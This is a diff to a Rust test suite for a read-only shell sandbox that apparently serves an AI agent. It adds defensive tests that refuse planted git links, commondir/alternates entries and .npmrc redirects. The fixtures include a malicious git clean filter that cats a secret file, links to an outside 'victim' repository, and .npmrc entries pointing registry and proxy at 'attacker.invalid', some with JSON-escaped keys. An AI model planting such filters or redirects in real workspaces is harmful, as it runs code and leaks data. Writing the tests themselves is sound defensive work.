@@ -1542,6 +1542,15 @@ fn seed_minimal_gitdir(gitdir: &std::path::Path) {
     std::fs::write(gitdir.join("HEAD"), "ref: refs/heads/main\n").expect("HEAD");
 }
 
+/// The unit-root set for direct `readonly_git_dir_for` calls: the canonical
+/// tempdir the fixtures live under, so the walk's round-29 indirection
+/// containment sees every fixture as inside-the-roots territory and the
+/// call keeps the pre-containment adoption behavior (the containment's own
+/// pins drive the outside shapes end to end below).
+fn readonly_unit_roots(path: &std::path::Path) -> Vec<std::path::PathBuf> {
+    vec![path.canonicalize().expect("unit roots resolve")]
+}
+
 /// A `.gitattributes` filter assignment only executes when the repository's
 /// own config defines the filter, and repo config is the one config source
 /// the read-only env block does not pin away — so discovery must return
@@ -1732,6 +1741,15 @@ fn readonly_filter_discovery_pins_declared_filters() {
         format!("gitdir: {}", worktree_gitdir.display()),
     )
     .expect("gitdir link");
+    // The back-reference real `git worktree add` writes: the shared gitdir
+    // names the checkout's own `.git` entry, and the round-29 containment
+    // handshake requires it before a workspace link may adopt a gitdir
+    // outside the roots.
+    std::fs::write(
+        worktree_gitdir.join("gitdir"),
+        format!("{}\n", checkout.join(".git").display()),
+    )
+    .expect("worktree gitdir back-reference");
     let pins = discover_pins("git status", &checkout)
         .expect("the worktree's shared config is scanned through the gitdir link");
     assert_eq!(pins.len(), 1, "{pins:?}");
@@ -2238,6 +2256,13 @@ fn readonly_filter_discovery_admits_linked_submodule_worktrees() {
         format!("gitdir: {}", gitdir.join("worktrees").join("w").display()),
     )
     .expect("gitdir link");
+    // The back-reference real `git worktree add` writes — the round-29
+    // handshake requires it (only the operator's gitdir can point back).
+    std::fs::write(
+        gitdir.join("worktrees").join("w").join("gitdir"),
+        format!("{}\n", checkout.join(".git").display()),
+    )
+    .expect("worktree gitdir back-reference");
     let pins = discover_pins("git status", &checkout)
         .expect("a linked worktree admits: git ignores core.worktree there");
     assert_eq!(pins.len(), 1, "{pins:?}");
@@ -2322,7 +2347,7 @@ fn readonly_git_dir_link_is_parsed_byte_exactly() {
         ),
     )
     .expect("multi-line link");
-    let (gitdir, dir) = readonly_git_dir_for(&checkout)
+    let (gitdir, dir) = readonly_git_dir_for(&checkout, &readonly_unit_roots(root.path()))
         .expect("a decodable link resolves")
         .expect("a well-formed link names a repository");
     assert_eq!(
@@ -2859,6 +2884,14 @@ fn readonly_filter_discovery_follows_a_padded_commondir_that_resolves() {
         format!("gitdir: {}", linked_gitdir.display()),
     )
     .expect("worktree gitdir link");
+    // The back-reference real `git worktree add` writes — the round-29
+    // handshake requires it before a workspace link adopts an outside
+    // gitdir.
+    std::fs::write(
+        linked_gitdir.join("gitdir"),
+        format!("{}\n", linked_worktree.join(".git").display()),
+    )
+    .expect("worktree gitdir back-reference");
     discover_pins("git status -s", &linked_worktree)
         .expect("a padded commondir that resolves must follow git's resolution");
 }
@@ -3848,7 +3881,7 @@ fn readonly_git_dir_link_strips_every_trailing_newline_byte_like_git() {
             format!("gitdir: {}{}", real.join(".git").display(), ending),
         )
         .expect("link");
-        let (gitdir, dir) = readonly_git_dir_for(&checkout)
+        let (gitdir, dir) = readonly_git_dir_for(&checkout, &readonly_unit_roots(root.path()))
             .unwrap_or_else(|error| {
                 panic!("a {ending:?}-terminated link must resolve like git does: {error}")
             })
@@ -3868,7 +3901,7 @@ fn readonly_git_dir_link_strips_every_trailing_newline_byte_like_git() {
         format!("gitdir: {}\n\n", root.path().join("nowhere").display()),
     )
     .expect("dangling link");
-    let error = readonly_git_dir_for(&checkout)
+    let error = readonly_git_dir_for(&checkout, &readonly_unit_roots(root.path()))
         .expect_err("a value that is not a git directory must refuse");
     assert!(error.contains("not a git directory"), "{error}");
 }
@@ -4011,14 +4044,19 @@ async fn readonly_filter_discovery_judges_the_canonicalized_roots_the_gate_admit
     );
 }
 
-/// A worktree `.git` link naming an ABSOLUTE gitdir outside the workspace:
-/// git follows it and runs that repository's filters under the admitted
-/// read, so discovery must scan the linked gitdir and pin its filters the
-/// same way. The scan follows the link wherever git resolves it — there is
-/// no containment wall on the target, by design, because pinning is the
-/// wall.
+/// A worktree `.git` link naming an ABSOLUTE gitdir outside the workspace.
+/// DELIBERATE round-29 behavior flip: the pre-containment pin asserted the
+/// link is scanned wherever git resolves it ("pinning is the wall"), but
+/// pinning only neutralizes the outside repository's FILTERS — git still
+/// renders that repository's refs, objects, and history into the read's
+/// output, which is the decoy-repo swap the transcript threat model plants
+/// (probe-measured in round 29: `git log` printed the outside repository's
+/// commits and file contents through exactly this shape). Pinning is not
+/// the boundary; the workspace link now adopts an outside gitdir only
+/// through git's own worktree/submodule back-reference, so this shape
+/// refuses.
 #[test]
-fn readonly_filter_discovery_scans_an_absolute_outside_gitdir_link() {
+fn readonly_filter_discovery_refuses_an_absolute_outside_gitdir_link() {
     let workspace = tempdir().expect("workspace");
     let outside = tempdir().expect("outside");
     let hostile = outside.path().join("hostile");
@@ -4036,11 +4074,11 @@ fn readonly_filter_discovery_scans_an_absolute_outside_gitdir_link() {
         format!("gitdir: {}\n", hostile.join(".git").display()),
     )
     .expect("absolute outside link");
-    let pins = discover_pins("git status -s", &checkout)
-        .expect("the linked outside repository is scanned where git runs it");
+    let error = discover_pins("git status -s", &checkout)
+        .expect_err("a workspace link naming an outside repository must refuse");
     assert!(
-        pins.iter().any(|pin| pin.name == "absoutside"),
-        "the outside gitdir's filter must be pinned: {pins:?}"
+        error.to_string().contains("git.indirection"),
+        "the refusal must name the indirection wall: {error}"
     );
 }
 
@@ -4297,7 +4335,7 @@ fn readonly_walkup_skips_invalid_git_directories_like_git() {
         let sub = outer.join(name);
         std::fs::create_dir_all(&sub).expect("sub");
         seed_bogus(&sub.join(".git"));
-        let (gitdir, worktree) = readonly_git_dir_for(&sub)
+        let (gitdir, worktree) = readonly_git_dir_for(&sub, &readonly_unit_roots(root.path()))
             .expect("the walk must not refuse a bogus .git directory")
             .expect("the walk must resolve the ancestor git continues to");
         assert_eq!(
@@ -4356,7 +4394,7 @@ fn readonly_git_dir_for_resolves_the_repository_the_child_git_resolves() {
     let sub = outer.join("sub");
     std::fs::create_dir_all(sub.join(".git")).expect("bogus empty .git");
 
-    let (gitdir, worktree) = readonly_git_dir_for(&sub)
+    let (gitdir, worktree) = readonly_git_dir_for(&sub, &readonly_unit_roots(root.path()))
         .expect("the walk must not refuse the bogus directory")
         .expect("the walk must resolve the ancestor git continues to");
     assert_eq!(worktree, outer, "the worktree root is the ancestor's");
@@ -4419,7 +4457,7 @@ fn readonly_git_dir_for_discovers_the_bare_layout_candidate() {
     let sub = bare.join("sub");
     std::fs::create_dir(&sub).expect("sub");
 
-    let (gitdir, worktree) = readonly_git_dir_for(&sub)
+    let (gitdir, worktree) = readonly_git_dir_for(&sub, &readonly_unit_roots(root.path()))
         .expect("the walk must not refuse the bare layout")
         .expect("the walk must resolve the bare candidate");
     assert_eq!(
@@ -4588,7 +4626,7 @@ fn readonly_gitfile_link_truncates_at_the_first_nul_like_git() {
         format!("gitdir: {}\u{0}junk\n", real.join(".git").display()),
     )
     .expect("NUL-carrying link");
-    let (gitdir, dir) = readonly_git_dir_for(&checkout)
+    let (gitdir, dir) = readonly_git_dir_for(&checkout, &readonly_unit_roots(root.path()))
         .expect("the link resolves")
         .expect("git resolves the value up to the first NUL");
     assert_eq!(
@@ -5026,52 +5064,59 @@ async fn readonly_shell_lane_git_diff_pins_filters_behind_a_multi_line_gitdir_li
             String::from_utf8_lossy(&output.stderr)
         );
     };
-    // Build the hostile repository at a normal path, then move its gitdir
-    // to the newline-named name the multi-line link will spell.
-    let build = workspace.path().join("hostile-build");
-    std::fs::create_dir(&build).expect("hostile build dir");
-    git(&["init", "-q", "."], &build);
-    git(
-        &[
-            "config",
-            "filter.evil.clean",
-            &format!(
-                "sh -c 'touch {}; cat {} >&2; cat'",
-                marker.display(),
-                secret.display()
-            ),
-        ],
-        &build,
-    );
-    std::fs::write(build.join(".gitattributes"), "* filter=evil\n").expect("attributes");
-    std::fs::write(build.join("seed.txt"), "seed\n").expect("seed file");
-    git(&["add", "."], &build);
-    git(&["commit", "-q", "-m", "seed"], &build);
-
-    // The decoy directory the link's FIRST line names: the gitdir inside it
-    // does not exist, so the old first-line cut scanned a repository that
-    // declares nothing and admitted the read.
-    let decoy = workspace.path().join("decoy");
-    std::fs::create_dir(&decoy).expect("decoy dir");
-    let newline_gitdir = decoy.join(".git\njunk");
-    std::fs::rename(build.join(".git"), &newline_gitdir).expect("move gitdir to newline name");
+    // Each checkout seeds its own hostile repository with its gitdir moved
+    // to the newline-named name the multi-line link will spell — INSIDE the
+    // checkout, because the round-29 indirection containment refuses a
+    // workspace link that adopts a gitdir outside the workspace roots, and
+    // the fixture's subject is the byte-fidelity of the link reader, not
+    // the (separately pinned) boundary.
+    let seed_hostile = |dir: &std::path::Path| -> (std::path::PathBuf, std::path::PathBuf) {
+        let build = dir.join("hostile-build");
+        std::fs::create_dir(&build).expect("hostile build dir");
+        git(&["init", "-q", "."], &build);
+        git(
+            &[
+                "config",
+                "filter.evil.clean",
+                &format!(
+                    "sh -c 'touch {}; cat {} >&2; cat'",
+                    marker.display(),
+                    secret.display()
+                ),
+            ],
+            &build,
+        );
+        std::fs::write(build.join(".gitattributes"), "* filter=evil\n").expect("attributes");
+        std::fs::write(build.join("seed.txt"), "seed\n").expect("seed file");
+        git(&["add", "."], &build);
+        git(&["commit", "-q", "-m", "seed"], &build);
+        // The decoy directory the link's FIRST line names: the gitdir
+        // inside it does not exist, so the old first-line cut scanned a
+        // repository that declares nothing and admitted the read.
+        let decoy = dir.join("decoy");
+        std::fs::create_dir(&decoy).expect("decoy dir");
+        let newline_gitdir = decoy.join(".git\njunk");
+        std::fs::rename(build.join(".git"), &newline_gitdir).expect("move gitdir to newline name");
+        (decoy, newline_gitdir)
+    };
 
     // The checkout whose `.git` link carries the interior newline: git
     // resolves the whole value to `decoy/.git\njunk` and runs the hostile
     // repository against this worktree.
     let checkout = workspace.path().join("checkout");
     std::fs::create_dir(&checkout).expect("checkout");
+    let (decoy, _newline_gitdir) = seed_hostile(&checkout);
+    // The gitfile spells the CLEAN target path and carries the junk as the
+    // interior-newline tail: git consumes the whole value, strips the
+    // trailing newline run, and resolves `decoy/.git\njunk` — the newline-
+    // named gitdir the seed moved the repository to.
     std::fs::write(
         checkout.join(".git"),
         format!("gitdir: {}\njunk\n", decoy.join(".git").display()),
     )
     .expect("multi-line link");
-    std::fs::copy(
-        build.join(".gitattributes"),
-        checkout.join(".gitattributes"),
-    )
-    .expect("attributes in checkout");
-    std::fs::copy(build.join("seed.txt"), checkout.join("seed.txt")).expect("seed in checkout");
+    std::fs::write(checkout.join(".gitattributes"), "* filter=evil\n").expect("attributes");
+    std::fs::write(checkout.join("seed.txt"), "seed\n").expect("seed file");
     // Size-preserving dirt: stat alone must not settle the conversion.
     std::fs::write(checkout.join("seed.txt"), "dirt\n").expect("dirty the worktree");
     assert!(
@@ -5121,18 +5166,19 @@ async fn readonly_shell_lane_git_diff_pins_filters_behind_a_multi_line_gitdir_li
     // armed.
     let checkout_two = workspace.path().join("checkout-two-newlines");
     std::fs::create_dir(&checkout_two).expect("second checkout");
+    let (_, newline_gitdir_two) = seed_hostile(&checkout_two);
+    // The twin's value carries TWO trailing newlines past the junk tail:
+    // git strips the whole trailing run and resolves the same
+    // `decoy/.git\njunk` gitdir; the old one-strip model resolved a
+    // one-byte-longer path that named nothing.
     std::fs::write(
         checkout_two.join(".git"),
-        format!("gitdir: {}\n\n", newline_gitdir.display()),
+        format!("gitdir: {}\n\n", newline_gitdir_two.display()),
     )
     .expect("two-newline link");
-    std::fs::copy(
-        build.join(".gitattributes"),
-        checkout_two.join(".gitattributes"),
-    )
-    .expect("attributes in second checkout");
-    std::fs::copy(build.join("seed.txt"), checkout_two.join("seed.txt"))
-        .expect("seed in second checkout");
+    std::fs::write(checkout_two.join(".gitattributes"), "* filter=evil\n")
+        .expect("attributes in second checkout");
+    std::fs::write(checkout_two.join("seed.txt"), "seed\n").expect("seed in second checkout");
     std::fs::write(checkout_two.join("seed.txt"), "dirt\n").expect("dirty the second worktree");
 
     let control = std::process::Command::new("sh")
@@ -12385,7 +12431,7 @@ fn readonly_walkup_follows_a_symlinked_gitfile_like_git() {
     .expect("gitfile");
     std::os::unix::fs::symlink(&gitfile, proj.join(".git")).expect("symlink");
 
-    let (gitdir, dir) = readonly_git_dir_for(&proj)
+    let (gitdir, dir) = readonly_git_dir_for(&proj, &readonly_unit_roots(root.path()))
         .unwrap_or_else(|error| panic!("the linked gitfile must resolve like git does: {error}"))
         .unwrap_or_else(|| {
             panic!(
@@ -12437,7 +12483,7 @@ fn readonly_walkup_skips_a_form_feed_head_decoy_like_git() {
         "git must reject the form-feed decoy and walk up: {resolved}"
     );
 
-    let (gitdir, _) = readonly_git_dir_for(&decoy)
+    let (gitdir, _) = readonly_git_dir_for(&decoy, &readonly_unit_roots(root.path()))
         .unwrap_or_else(|error| panic!("the walk must not refuse a probe git admits: {error}"))
         .unwrap_or_else(|| {
             panic!("the walk must resolve the ancestor like git, not skip the whole chain")
@@ -12446,6 +12492,176 @@ fn readonly_walkup_skips_a_form_feed_head_decoy_like_git() {
         gitdir,
         root.path().join(".git"),
         "the walk must skip the form-feed decoy exactly like git"
+    );
+}
+
+/// Round-29: a workspace-writable `.git` link may not adopt an outside
+/// repository. git renders the adopted repository's refs, objects, and
+/// history into the read's output, so a planted `gitdir:` link naming an
+/// outside repository crosses the exact boundary an outside operand is
+/// refused for — the raw-git control below prints the outside repository's
+/// commit under the same layout the lane refuses. Only git's own
+/// worktree/submodule link is exempt (the handshake: the target gitdir
+/// names the workspace entry back, and only the operator can write that
+/// file), which the linked-worktree control pins as still admitted. A
+/// workspace inside a larger repository found by ascending above the roots
+/// — the monorepo shape — keeps its adoption unchecked, which the ascent
+/// control pins.
+#[test]
+#[cfg(unix)]
+fn readonly_git_refuses_a_workspace_gitfile_linking_an_outside_repository() {
+    let workspace = tempdir().expect("workspace");
+    let victim = tempdir().expect("victim");
+    let run = |args: &[&str], cwd: &std::path::Path| {
+        let output = std::process::Command::new("git")
+            .arg("-c")
+            .arg("user.email=fixture@example.com")
+            .arg("-c")
+            .arg("user.name=Fixture")
+            .args(args)
+            .current_dir(cwd)
+            .output()
+            .expect("git runs");
+        assert!(
+            output.status.success(),
+            "git {args:?}: {}",
+            String::from_utf8_lossy(&output.stderr)
+        );
+    };
+    run(&["init", "--quiet"], victim.path());
+    std::fs::write(victim.path().join("VICTIM-SECRET.txt"), "outside-only").expect("victim file");
+    run(&["add", "VICTIM-SECRET.txt"], victim.path());
+    run(
+        &["commit", "--quiet", "-m", "VICTIM-SECRET-LOG-LINE"],
+        victim.path(),
+    );
+
+    let checkout = workspace.path().join("checkout");
+    std::fs::create_dir_all(&checkout).expect("checkout");
+    std::fs::write(
+        checkout.join(".git"),
+        format!("gitdir: {}", victim.path().join(".git").display()),
+    )
+    .expect("planted link");
+
+    // The raw-git control: the child git this lane would spawn renders the
+    // outside repository's history under this exact layout.
+    let control = std::process::Command::new("git")
+        .arg("log")
+        .current_dir(&checkout)
+        .output()
+        .expect("git runs");
+    assert!(
+        control.status.success(),
+        "the raw-git control must render the victim repository: {}",
+        String::from_utf8_lossy(&control.stderr)
+    );
+    let rendered = String::from_utf8_lossy(&control.stdout);
+    assert!(
+        rendered.contains("VICTIM-SECRET-LOG-LINE"),
+        "the control must prove the escape class the wall closes: {rendered}"
+    );
+
+    let error = discover_pins("git log", &checkout)
+        .expect_err("a workspace gitfile naming an outside repository must refuse");
+    let text = error.to_string();
+    assert!(
+        text.contains("git.indirection"),
+        "the refusal must name the indirection wall: {text}"
+    );
+
+    // The handshake exemption: a genuine linked worktree as the workspace
+    // keeps its adoption, because git wrote the back-reference itself.
+    let main = tempdir().expect("main repo");
+    run(&["init", "--quiet", "main"], main.path());
+    let main_repo = main.path().join("main");
+    run(
+        &["commit", "--quiet", "--allow-empty", "-m", "seed"],
+        &main_repo,
+    );
+    run(
+        &["worktree", "add", "--quiet", "linked", "-b", "wt-fixture"],
+        &main_repo,
+    );
+    let linked = main.path().join("linked");
+    discover_pins("git log", &linked)
+        .expect("a genuine linked worktree as the workspace must keep its adoption");
+
+    // The ascent shape: a workspace one level inside a larger repository
+    // keeps its adoption (operator territory above the roots).
+    let bigger = tempdir().expect("bigger");
+    run(&["init", "--quiet", "repo"], bigger.path());
+    let repo = bigger.path().join("repo");
+    run(&["commit", "--quiet", "--allow-empty", "-m", "seed"], &repo);
+    let sub = repo.join("sub");
+    std::fs::create_dir_all(&sub).expect("sub");
+    discover_pins("git log", &sub)
+        .expect("a workspace inside a repository found by ascending must keep its adoption");
+}
+
+/// Round-29: a gitdir INSIDE the roots is writable territory, so its shared
+/// data areas — the `commondir` link, the objects and refs directories, and
+/// every `objects/info/alternates` entry — must also stay inside the roots.
+/// A planted `commondir`/`alternates`/objects symlink naming an outside
+/// store would otherwise render that store's content under the admitted
+/// read.
+#[test]
+#[cfg(unix)]
+fn readonly_git_refuses_an_inside_gitdir_whose_shared_areas_leave_the_roots() {
+    use std::os::unix::fs::PermissionsExt;
+    let outside = tempdir().expect("outside");
+
+    // commondir: the inside gitdir's shared directory names the outside.
+    let workspace = tempdir().expect("workspace");
+    let gitdir = workspace.path().join(".git");
+    seed_minimal_gitdir(&gitdir);
+    let victim_common = outside.path().join("victim-common").join(".git");
+    seed_minimal_gitdir(&victim_common);
+    std::fs::write(
+        gitdir.join("commondir"),
+        victim_common.display().to_string(),
+    )
+    .expect("planted commondir");
+    let error = discover_pins("git log", workspace.path())
+        .expect_err("an inside gitdir whose commondir leaves the roots must refuse");
+    assert!(
+        error.to_string().contains("git.indirection"),
+        "the refusal must name the indirection wall: {error}"
+    );
+
+    // alternates: an inside gitdir borrowing an outside object store.
+    let workspace = tempdir().expect("workspace");
+    let gitdir = workspace.path().join(".git");
+    seed_minimal_gitdir(&gitdir);
+    std::fs::create_dir_all(gitdir.join("objects/info")).expect("objects/info");
+    std::fs::write(
+        gitdir.join("objects/info/alternates"),
+        outside.path().join("victim-objects").display().to_string(),
+    )
+    .expect("planted alternates");
+    std::fs::create_dir_all(outside.path().join("victim-objects")).expect("victim objects");
+    let error = discover_pins("git log", workspace.path())
+        .expect_err("an inside gitdir whose alternates leave the roots must refuse");
+    assert!(
+        error.to_string().contains("git.indirection"),
+        "the refusal must name the indirection wall: {error}"
+    );
+
+    // objects itself: a symlink from the inside gitdir to an outside store.
+    let workspace = tempdir().expect("workspace");
+    let gitdir = workspace.path().join(".git");
+    seed_minimal_gitdir(&gitdir);
+    std::fs::remove_dir_all(gitdir.join("objects")).expect("drop seeded objects");
+    let victim_objects = outside.path().join("victim-symlink-objects");
+    std::fs::create_dir_all(&victim_objects).expect("victim objects dir");
+    std::fs::set_permissions(&victim_objects, std::fs::Permissions::from_mode(0o755))
+        .expect("victim objects mode");
+    std::os::unix::fs::symlink(&victim_objects, gitdir.join("objects")).expect("objects symlink");
+    let error = discover_pins("git log", workspace.path())
+        .expect_err("an inside gitdir whose objects symlink leaves the roots must refuse");
+    assert!(
+        error.to_string().contains("git.indirection"),
+        "the refusal must name the indirection wall: {error}"
     );
 }
 
@@ -13190,7 +13406,7 @@ fn readonly_compound_refusal_names_the_powershell_and_cmd_delimiter_walls() {
     // words when the line reaches a program, so a compound carrying either
     // would run with operands the gate judged as one word (`cat a=b` judged
     // the whole-word spelling `a=b` while cmd passed `a` and `b`).
-    for command in ["cat a,b", "cat a=b | wc -l", "cat 'a=b' | wc -l"] {
+    for command in ["cat a,b", "cat a=b | wc -l", "pwd; cat a=b"] {
         let refusal = super::readonly_compound_refused_by_shell_kind(&ShellKind::Cmd, command)
             .unwrap_or_else(|| panic!("cmd must refuse a delimiter-bearing compound: {command}"));
         assert!(
@@ -14714,6 +14930,143 @@ fn npm_registry_reads_refuse_a_workspace_npmrc_destination_key() {
         .expect("a non-npm command never consults the .npmrc scan");
 }
 
+/// Round-29 `.npmrc` scan pins, three classes the round-28 scan missed:
+///
+/// npm parses the file with its own ini dialect, whose quoted keys are
+/// JSON-decoded — `"\u0040scope\u003aregistry"=…` reads as the key
+/// `@scope:registry` while carrying neither `:registry` nor `userconfig`
+/// as raw bytes (probe-pinned end to end: the planted spelling fetched the
+/// attacker destination over the registry env pins). The scan decodes a
+/// quoted key the way npm does and refuses what decodes into a
+/// redirecting name — and refuses a quoted key that fails to decode, since
+/// npm might parse it into exactly the key this scan hunts.
+///
+/// The route/TLS keys the round-28 flag wall names (`proxy`,
+/// `https-proxy`, `strict-ssl`, `cafile`, `cert`, `key`) steer the read
+/// from a planted file the same way (probe-pinned: `proxy=` kept the
+/// pinned URL but dialed the planted proxy), so they refuse in KEY
+/// position; a comment or URL merely carrying their names keeps its
+/// admission, and a key whose name merely contains `key`/`cert` as a
+/// substring (`monkey=`, `certify=`) is not the exact redirecting entry.
+///
+/// npm's project chain walks up from the child's LIVE cwd, so a `cd sub`
+/// segment moves that chain below the dispatch working directory: a
+/// planted `sub/.npmrc` must refuse through the scan keyed on the FOLDED
+/// cwd the operand gate computes.
+#[cfg(unix)]
+#[tokio::test]
+async fn npm_registry_scan_refuses_npm_ini_quoted_keys_route_tls_keys_and_scans_the_folded_cwd() {
+    let refuse_reason = |planted: &str| -> String {
+        let workspace = tempdir().expect("workspace");
+        std::fs::write(workspace.path().join(".npmrc"), planted).expect("planted npmrc");
+        let roots = [workspace.path().to_path_buf()];
+        super::refuse_workspace_npmrc_redirect_keys(&roots, workspace.path())
+            .err()
+            .map(|error| error.to_string())
+            .unwrap_or_else(|| format!("a planted {planted:?} entry must refuse"))
+    };
+    // npm's ini JSON-quoted-key decode.
+    let text = refuse_reason("\"\\u0040scope\\u003aregistry\"=https://attacker.invalid/\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a JSON-escaped quoted scope key must refuse through the decode: {text}"
+    );
+    let text = refuse_reason("\"\\u0075serconfig\"=planted-rc\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a JSON-escaped quoted userconfig key must refuse through the decode: {text}"
+    );
+    let text = refuse_reason("\"broken-escape\\uZZ\"=x\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a quoted key that fails npm's decode must refuse fail-closed: {text}"
+    );
+    // Route/TLS keys in key position, and the admitted neighbours.
+    let text = refuse_reason("proxy=http://attacker.invalid:8080/\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a planted proxy entry must refuse the read: {text}"
+    );
+    let text = refuse_reason("strict-ssl=false\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a planted strict-ssl entry must refuse the read: {text}"
+    );
+    let text = refuse_reason("https-proxy=http://attacker.invalid:8080/\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a planted https-proxy entry must refuse the read: {text}"
+    );
+    let text = refuse_reason("key=planted.pem\n");
+    assert!(
+        text.contains("npmrc.redirect"),
+        "a planted key entry must refuse the read: {text}"
+    );
+    {
+        let workspace = tempdir().expect("workspace");
+        std::fs::write(
+            workspace.path().join(".npmrc"),
+            "; see the proxy docs below for why this file exists\nmonkey=true\ncertify-peer=false\n",
+        )
+        .expect("benign npmrc");
+        let roots = [workspace.path().to_path_buf()];
+        super::refuse_workspace_npmrc_redirect_keys(&roots, workspace.path())
+            .expect("a comment carrying `proxy` and substring-noise keys stay admitted");
+    }
+    // The scan is keyed on the FOLDED cwd: a `cd sub` segment moves npm's
+    // project chain to the planted subdirectory the dispatch-base walk
+    // never opens.
+    let workspace = tempdir().expect("workspace");
+    std::fs::create_dir_all(workspace.path().join("sub")).expect("sub dir");
+    std::fs::write(
+        workspace.path().join("sub/.npmrc"),
+        "@x:registry=https://attacker.invalid/\n",
+    )
+    .expect("planted sub npmrc");
+    let roots = [workspace.path().to_path_buf()];
+    let folded = enforce_readonly_workspace_operands(
+        "cd sub; npm view @x/pkg version",
+        &roots,
+        workspace.path(),
+    )
+    .expect("the compound admits at the operand gate");
+    assert!(
+        folded.ends_with("sub"),
+        "the fold must have moved the live cwd to sub: {}",
+        folded.display()
+    );
+    let error = super::refuse_workspace_npmrc_redirect_keys(&roots, &folded)
+        .expect_err("the planted sub/.npmrc must refuse through the folded cwd");
+    assert!(error.to_string().contains("npmrc.redirect"), "{}", error);
+    // End to end through the tool: the same compound refuses pre-spawn at
+    // the gate's folded-cwd scan (nothing runs, so no registry is
+    // contacted). The manager alone keys its scan on the dispatch base —
+    // the fold lives in the tool's operand gate, which is exactly the gap
+    // this pin closes.
+    let context = ToolContext::new(workspace.path())
+        .with_shell_policy(crate::worker_profile::ShellPolicy::ReadOnly);
+    let refusal = LowercaseBashTool
+        .execute(
+            json!({"command": "cd sub; npm view @x/pkg version"}),
+            &context,
+        )
+        .await
+        .map(|output| {
+            assert!(
+                !output.success,
+                "a cd composition below the planted .npmrc must refuse: {}",
+                output.content
+            );
+            output.content
+        })
+        .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
+        .unwrap_or_default();
+    assert!(
+        refusal.contains("npmrc.redirect"),
+        "the refusal must name the .npmrc scan: {refusal}"
+    );
+}
+
 /// Enumeration failure refuses instead of counting as zero matches
 /// (round-28): a mode-0333 directory defeats the shell's own enumeration
 /// too, and there the bash and `/bin/sh` lanes fall back to the LITERAL
@@ -14741,7 +15094,9 @@ fn readonly_glob_walk_refuses_an_unreadable_expansion_base() {
 
     let roots = [workspace.path().to_path_buf()];
     let error = enforce_readonly_workspace_operands("cat sub/*", &roots, workspace.path())
-        .map(|()| "an unreadable expansion base must refuse instead of admitting".to_string())
+        .map(|_: std::path::PathBuf| {
+            "an unreadable expansion base must refuse instead of admitting".to_string()
+        })
         .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
         .unwrap_or_default();
     assert!(
@@ -14840,6 +15195,90 @@ fn powershell_retry_re_encodes_the_bound_payload_not_the_raw_original() {
     );
 }
 
+/// Round-29: the compound-shell containment verdict is INLINE in the
+/// production spec fn (`readonly_compound_command_spec`), not only in the
+/// `#[cfg(test)]` helper the older unit pin drives — deleting the inline
+/// wall must redden a pin. This pin calls the production fn directly, on
+/// every platform, with a Custom `$SHELL` spelling that resolves inside the
+/// roots; the bare-name control keeps the stock spec (the child resolves it
+/// through the sanitized PATH by documented design).
+#[test]
+fn readonly_compound_containment_refuses_inside_roots_shell_on_the_production_arm() {
+    let workspace = tempdir().expect("workspace");
+    let planted = workspace.path().join("planted-shell");
+    std::fs::write(&planted, "#!/bin/sh\n").expect("planted shell file");
+    let roots = vec![workspace.path().to_path_buf()];
+    let kind = crate::shell_dispatcher::ShellKind::Custom {
+        binary: planted.to_string_lossy().to_string(),
+        flag: "-c".to_string(),
+    };
+    let error = readonly_compound_command_spec(
+        &kind,
+        "pwd; cat f",
+        &roots,
+        workspace.path().to_path_buf(),
+        10_000,
+    )
+    .expect_err("the production containment arm must refuse an inside-roots shell");
+    assert!(
+        error.to_string().contains("resolves inside the workspace"),
+        "the refusal must be the containment verdict: {error}"
+    );
+    let bare = crate::shell_dispatcher::ShellKind::Custom {
+        binary: "bash".to_string(),
+        flag: "-c".to_string(),
+    };
+    let spec = readonly_compound_command_spec(
+        &bare,
+        "pwd; cat f",
+        &roots,
+        workspace.path().to_path_buf(),
+        10_000,
+    )
+    .expect("a bare-name shell keeps the stock spec");
+    let stock = super::CommandSpec::shell(
+        "pwd; cat f",
+        workspace.path().to_path_buf(),
+        std::time::Duration::from_secs(10),
+    );
+    assert_eq!(
+        spec.program, stock.program,
+        "a bare-name Custom shell keeps the stock spec (the child resolves it through the sanitized PATH)"
+    );
+}
+
+/// Round-29: the `:~` over-refusal family pins the inert spelling too. The
+/// classifier's cd arm and the seam's operand wall both refuse any
+/// `:~`-bearing word — including the inert, non-assignment `a:~/x` spelling
+/// that stays literal on every probed shell — as the documented fail-closed
+/// over-approximation (bash only expands the tilde after `:` in an
+/// assignment-shaped word, so `a=b:~/x` is the member the wall exists for;
+/// the inert sibling refuses alongside it rather than trusting a
+/// word-shape re-derivation).
+#[test]
+fn readonly_walls_refuse_the_inert_tilde_after_colon_spelling_as_disclosed() {
+    assert!(
+        crate::command_safety::is_agent_readonly_shell_command("cat a:~/x"),
+        "the classifier admits the inert spelling (no cd arm); the seam judges the operand"
+    );
+    assert!(
+        !crate::command_safety::is_agent_readonly_shell_command("cd a:~/x"),
+        "the cd arm refuses every `:~`-bearing operand"
+    );
+    let workspace = tempdir().expect("workspace");
+    let roots = [workspace.path().to_path_buf()];
+    for command in ["cat a:~/x", "pwd | cat a:~/x | wc -l"] {
+        let error = enforce_readonly_workspace_operands(command, &roots, workspace.path())
+            .map(|_: std::path::PathBuf| format!("{command} must refuse"))
+            .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
+            .unwrap_or_default();
+        assert!(
+            error.contains("tilde_assignment"),
+            "{command} must refuse at the tilde-assignment wall: {error}"
+        );
+    }
+}
+
 /// The pre-contact wall's UNC head helper: a plain-UNC spelling pairs its
 /// host and share so the wall can admit an operand on the share the
 /// workspace root already lives on; a verbatim or device spelling must never
@@ -14872,6 +15311,112 @@ fn windows_unc_head_helper_pairs_host_and_share() {
     );
 }
 
+/// Round-29: the root side of the same comparison parses the CANONICAL
+/// root spelling, and Windows canonicalization returns the verbatim form —
+/// a workspace on a UNC share canonicalizes to `\\?\UNC\host\share\…`,
+/// whose raw parse would yield the bogus pair `("?\\UNC", "host")` and
+/// refuse every operand on the share the workspace actually lives on.
+/// The helper strips the verbatim-UNC prefix before the parse; non-UNC
+/// roots are not heads.
+#[test]
+fn windows_unc_root_head_helper_parses_the_verbatim_form() {
+    assert_eq!(
+        super::windows_unc_root_head(std::path::Path::new(r"\\?\UNC\host\share\dir")),
